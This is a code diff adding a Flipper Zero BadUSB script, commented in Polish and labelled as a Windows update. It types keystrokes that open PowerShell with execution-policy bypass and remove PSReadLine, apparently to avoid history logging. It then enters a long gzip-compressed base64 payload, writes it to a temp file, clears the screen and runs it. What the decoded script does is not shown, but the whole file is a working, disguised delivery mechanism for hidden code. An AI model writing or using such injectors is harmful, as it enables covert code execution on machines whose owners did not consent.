@@ -1,0 +1,115 @@
+REM Aktualizacja systemu Windows - Flipper Zero BadUSB
+REM Wygenerowano z win_update.ps1 (2026-12-15)
+REM Wymaga: Windows 10/11, uklad klawiatury Polski (programisty) albo US
+DELAY 1000
+GUI r
+DELAY 1000
+STRING powershell -NoProfile -NoExit -ExecutionPolicy Bypass
+ENTER
+DELAY 3000
+STRING Remove-Module PSReadLine -ErrorAction SilentlyContinue; $b=''
+ENTER
+DELAY 500
+STRING $b+='H4sIAAAAAAACA61ZbXPbNhL+rl+xo2hKcWLRjp3e9Zxxr7LstJrEL2M5l7aOLweTsAyLAliQtCx5'
+ENTER
+STRING $b+='/N/vWYCSKL+1M01nkoh42V3sPvvsAn1FO9/yv8YroonSX8ssEYWMsvwNdUiMilKkaibia0GflU7M'
+ENTER
+STRING $b+='JN/mlTT/ok9uPbXzaV7I8RplJrNiMlJrhG9rJlqNVLhGIkvVCGKwElqGsgjXvJzlxEzSYJTKrKQD'
+ENTER
+STRING $b+='FVuTm8sCQqZDLYrSTpeDtCcvpU6kjVjC5+lYDAWVrFUrqUkkY6VVXlhRGCtwiFyMKcNWRYawgsxI'
+ENTER
+STRING $b+='yzF96vbc/mNDMzEyOp5JrUoq83IiKJ+Ya2LD3tG1zFNFhZ3JC7HGcjKjS1hrZV4IWzgZp9N0BDFa'
+ENTER
+STRING $b+='jBR1B71+f3vhnmMzkXZwJdOUvo/eUDybFsJJVnQhZ7R7dEDXUE/dw0GfZX3bmLb2rTW2GxfK6GML'
+ENTER
+STRING $b+='t1mpY0k7FPSMLpQuZdBoHVszxGny1QUDlUpdpNPlwkZL5d1kjMn22UDGpVXFNDq2SscqE2lUnXgx'
+ENTER
+STRING $b+='cP7Con4C2Zg5397+WRa90kJt0Q7DqJ/39YlJZbtB9ML+3VKlhV8JEd16xMOGuqR2R5uCvL0h3UHY'
+ENTER
+STRING $b+='ZwiSnV9MXlDQraN68qf4yUwxUdImM5owdoAgxk5AnffGyqE1pU56JjWWfkOUzQTKCsCVlRINGCMd'
+ENTER
+STRING $b+='eDiGg7EDTj0WxRVkAhY5wyKSt5I6/5H2gk5K3cWiWsyw32TU6dphOYaHPsIs+qntJBMFnUMDyZeQ'
+ENTER
+STRING $b+='Gazha/8W/nKRNqmKpzy2O81EnrvZQ7N/qwr3873f0Q6adxv3TRzkklrHg54Zj4VO2LwwdCqe9Vky'
+ENTER
+STRING $b+='UyKF60gbuK9ySnvFcWFEp4ZnDI0NMgNJNh5pET/lt5+tlBoa7ykWRXxVua6uffdjd2+bLqwY0Wxo'
+ENTER
+STRING $b+='kinpWsSUeByzFeLKkLx2IrR4SvmJTJy6Ezk2N7LTB4lR5yNUW5G6UK26xglAhqxG6UGu8Fnwx0oQ'
+ENTER
+STRING $b+='l27cNxoOENTiw0Sf+tGJmOBvj+VTVaQu4bpPcG2w9Ml9oxXfYB3yxRmJyGfSFlMKfvnw8WD7y+Do'
+ENTER
+STRING $b+='/enn7sn+lwVPfplz0OHplyrFALMcBgd/Yn7L5JrTnHX11LivQXVMCxC4tfn1CHoFFg4HjvJflhVG'
+ENTER
+STRING $b+='PZHxTKMWz3ZzZ4fq590mIJHu3txT+wKpndDd5n10t3Ufgg+bDp+waI3ggWhP5VkqptVJ/Fh1OmaF'
+ENTER
+STRING $b+='xI982j0JQVh5bFVWbF+kEpjZoY3FSMXeGGtdijSXjcZlqf0JPlgzap8BSzjheetQzCbg/TO/7yI1'
+ENTER
+STRING $b+='8ei8tZua0WNaCVa/m50fyW9vPkZdbyr0nCjoO3ISn8d/0+PfSwO6W+3W12j/NpbOs9EBuEUMZdh8'
+ENTER
+STRING $b+='Ht0rnnj92gEUuHxFh8jczMwmJkXpQ37SyIyz0lVuhQRHRo1iLKnlk2rM6a2bJJ3TaYZkOBRjmWfC'
+ENTER
+STRING $b+='QwQdgR/xxe8pQjuQ4wtpUceRtW74f87K4GwvTfvjzNii3RxJq2W6tRkladoMzykrL0Br6CqAvZjk'
+ENTER
+STRING $b+='LWzUVCpd0EAWp1dWimTBgKDdQrbdpMzfp2KYh+84PGc3RiXnZ97IyJmH+vHc/jMWsLV5vvnm7T/f'
+ENTER
+STRING $b+='/rD1j7f/Chu1fGwwUihYbYQC55lWznS/Q4dy0jm6uJZxQR2QSPVzkaGR3xMNsJpTpNoY9VLQWtHN'
+ENTER
+STRING $b+='0CdAG2b6e8wQq+3ZA7gFXG1m5UjoB+GiNgiYg1yAAxFflY4EgS7LIoyiiKW0LhkwnAteO1xRSG/a'
+ENTER
+STRING $b+='QAobX0nbDiP/sx1wiUYQUiBpZ4NAi9TPf1EJKvrORsCFo5VymfrLh/f/AK4p9l4CvwLubbdKUrqy'
+ENTER
+STRING $b+='rFqSh1VmvAKwxupajKdksvjaaJFq1B+dRThlMkwFSGClAHCtvVYhqaraXzNSTYIirCRqmRPKXUOr'
+ENTER
+STRING $b+='jHYB/Fwe6XRKHeQPRqrTujjsyitxo4wFqekT+UcJFvmUS9vXSBlYR3HFeo7+vUzfiZTRfpmKbswp'
+ENTER
+STRING $b+='KxNeiiH/yRPtsNrhAeo8GCG9YNGjUtzE52umgDJytSNsVuXGncDt7MFrcLr8gzZY1QOU7HIZ5coN'
+ENTER
+STRING $b+='P9eBEryrKhakNR6pPDYXaIIcutqtup6QYcQ2tJL0SQzt4RKQGpEwivyyeUB5OQtaZCbPzZf7xYVJ'
+ENTER
+STRING $b+='zDfCEmtid1SR7ucLw1xAKgtY4dz1YOSFY934A8cWV0ALBeyTMhGpodyxKfqUeNWzT3rUA8tMFj5d'
+ENTER
+STRING $b+='qnA+dZeVyTQV8UxcL3hZOFcr7VLssbPnuVn5mtfVvc0qeNz6Tzddban8fctyf7qjTWacow8AxZb/'
+ENTER
+STRING $b+='RTPi6iHGDJS3PMZVCb+/59/zHssEzmXwPY404pr7jvBvJy2odj4ee/16ns8tG7MxsClCx+GtPZF5'
+ENTER
+STRING $b+='mRYQEUb+Z88k0q9mA31IbhmCuhA4xgc5bZ+Brs8hLHT5hdmz+cg5IilR5jHeHJmENTarjGvFJp0L'
+ENTER
+STRING $b+='hB0c203eH7iuNKg21qe33LRv9oOl4AC1NqiErvQ6nNZob865v/HNDO613hncyLkz+kx+XL/ZuiU9'
+ENTER
+STRING $b+='sQFDSW/d+VYrulO8ACu78kReGFMwSylbUc7j5qewjqwWxaz76JruC9qCyXxP6Pth8kv8DebFJjB8'
+ENTER
+STRING $b+='oqcnqvYzzhMMyUxPqT3jaAKP5TU1PTK5p188E6jm8p0gdJczVwkCJ75quL0jvqubV2ZDi0SnTgdI'
+ENTER
+STRING $b+='x9+5s5A/HQd3clOiq+8IXIQl37Ty5RTamhG6q9rc3Msfu4PT/V/7p72jvX3qoARtPHHONh/00+fu'
+ENTER
+STRING $b+='z93t+Xmr94Zp6vgCeEQTvXF7t7H96w/3OFI8k3m8PDDuTyhpbikTwmxOLCCO2N/d6naEL1xLa3F2'
+ENTER
+STRING $b+='Dlzypw/y8traEuPqqlFv/2ttXmCBrfVYjW8218fJeD0BIDJY00tx33S9X3Cwd/B1X4OxMqtyeYBT'
+ENTER
+STRING $b+='Wo2W5gD3sKHz49eVr403weNOsVYT2319Y0aSDTqQxRWSuOPKblUK2OKOn3Dqq/YlFnq++qHs8ClE'
+ENTER
+STRING $b+='/p5K1HBTZ29ZC8Xyiao9R6mPDDpl5G/w4iUWn4crlWIGZWq1UiD8ppgYO/N66EfaVWh7TSHRtP1Y'
+ENTER
+STRING $b+='FeHZinnBX4v44+czfrOrHteqLG+NMyYFXbr6WV1a3RhD4SDrVTWI2+PyqZeKWndc734ggpup+UfU'
+ENTER
+STRING $b+='BS3cKFvm+1owfz3RpCyMBOZx2umEuUFp/C00vnhzPf1rrQtVsYe9A+XPJ59E1sPmefHS6L2rZbC8'
+ENTER
+STRING $b+='uv/Ni8MPYd01jdVbI/vpFJTcce8Lf3qdf3CXnw/7Q3/ploWpHPBltQIEL5eAv2kFQ8No5tRdkcsE'
+ENTER
+STRING $b+='dzJ7o2LwXWXFMaKJr79gxIPZh9iYU6lr5AGHuRD//lw+mw0PpPsngSdb5B3A3RQI8XYldIVzoXJn'
+ENTER
+STRING $b+='57lHLCipuoF6rweBv3vKZ2pZtFHb3MTXzaleO564w3P/+E0fqJ7x9CLrJ1fYQe0zbMj9IysarO6N'
+ENTER
+STRING $b+='UCkn7LJdri04QR5wF+Zi6VrnOhm0BMLMS+ZhtGV8heSNkcKa/y+BJD7R7N90VqwfngfzGiuoM3ZS'
+ENTER
+STRING $b+='gv+eFafT386DeY39jvKrsgAWtavw65bWC9raoPWYWzEPisw8uAoLcFt5vb3YSusiDB4x9Xz7TLDA'
+ENTER
+STRING $b+='PEL4MpXPmJoxLP37fURdCPPt+4rAoCLe/wPzCHI/oRkAAA=='
+ENTER
+REM Dekodowanie do %TEMP%, weryfikacja sumy kontrolnej i uruchomienie
+STRING $f="$env:TEMP\win_update.ps1"; $g=[IO.Compression.GZipStream]::new([IO.MemoryStream]::new(
+STRING [Convert]::FromBase64String($b)),[IO.Compression.CompressionMode]::Decompress); 
+STRING $o=[IO.File]::Create($f); $g.CopyTo($o); $o.Close(); 
+STRING if((Get-FileHash $f).Hash -eq 'e72044c8d1dd580e67b7cd8face2a0a765f8146e2651a3004966c5543888fdfb'){cls; & $f}
+STRING else{'BLAD: plik uszkodzony przy wpisywaniu - uruchom ponownie'}
+ENTER
